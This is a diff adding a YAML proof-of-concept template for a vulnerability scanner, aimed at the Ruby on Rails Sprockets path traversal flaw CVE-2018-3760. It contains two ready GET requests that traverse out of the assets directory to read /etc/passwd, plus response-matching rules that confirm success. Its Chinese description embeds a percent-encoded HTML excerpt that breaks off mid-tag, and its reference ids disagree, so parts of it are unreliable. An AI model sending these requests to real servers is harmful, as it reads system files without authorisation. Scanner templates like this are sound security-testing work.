@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-4419'
+Name: 'Ruby On Rails 路径穿越漏洞.poc'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/assets/file:///usr/src/blog/app/assets/images/../../../../../../etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/assets/file:%2f%2f/usr/src/blog/app/assets/images/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Ruby On Rails 路径穿越漏洞.poc
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="Ruby-On-Rails-路径穿越漏洞"%3E%3C/a%3E%3Ch1 id="0835ea38"%3ERuby On Rails 路径穿越漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-03-29%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2018-3760%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：Ruby On Rails在开发环境下使用Sprockets作为静态文件服务器，Sprockets是编译及分发静态资源文件的Ruby库。在Sprockets部分版本中因为二次解码导致的路径穿越漏洞，攻击者可以利用%2e%2e/来跨越到根目录，读取或执行目标服务器上任意文件。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EGET /assets/file:%2f%2f/usr/src/blog/app/assets/images/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/etc/passwd HTTP/1.1%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应代码特征：200%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应内容特征：^(?=.*?root)(?=.%3Cem%3E?bin).%3C/em%3E?$%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E上传文件定位：%3C/p
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-3191）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=103191
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ruby On Rails 路径穿越漏洞.poc
+    Description: |
+      【语料描述】Ruby On Rails 路径穿越漏洞.poc
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="Ruby-On-Rails-路径穿越漏洞"%3E%3C/a%3E%3Ch1 id="0835ea38"%3ERuby On Rails 路径穿越漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-03-29%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2018-3760%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：Ruby On Rails在开发环境下使用Sprockets作为静态文件服务器，Sprockets是编译及分发静态资源文件的Ruby库。在Sprockets部分版本中因为二次解码导致的路径穿越漏洞，攻击者可以利用%2e%2e/来跨越到根目录，读取或执行目标服务器上任意文件。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EGET /assets/file:%2f%2f/usr/src/blog/app/assets/images/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/etc/passwd HTTP/1.1%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应代码特征：200%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E响应内容特征：^(?=.*?root)(?=.%3Cem%3E?bin).%3C/em%3E?$%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E上传文件定位：%3C/p
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-3191）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-3191)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-3191). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
